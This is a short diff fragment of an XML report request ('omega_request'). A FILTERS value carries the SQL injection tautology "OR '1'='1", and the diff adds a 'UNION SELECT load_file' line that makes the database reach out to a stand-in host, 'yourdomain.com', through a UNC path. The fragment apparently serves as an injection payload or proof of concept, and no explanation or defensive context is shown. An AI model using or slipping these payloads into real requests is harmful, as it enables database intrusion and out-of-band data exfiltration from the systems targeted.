@@ -31,3 +31,5 @@
 <FILTERS GLOBAL="BAAC_Purpose NOT IN ('J', 'O') OR '1'='1" />
 </REPORT>
 </omega_request>
+
+UNION SELECT load_file('\\yourdomain.com\file.txt')--
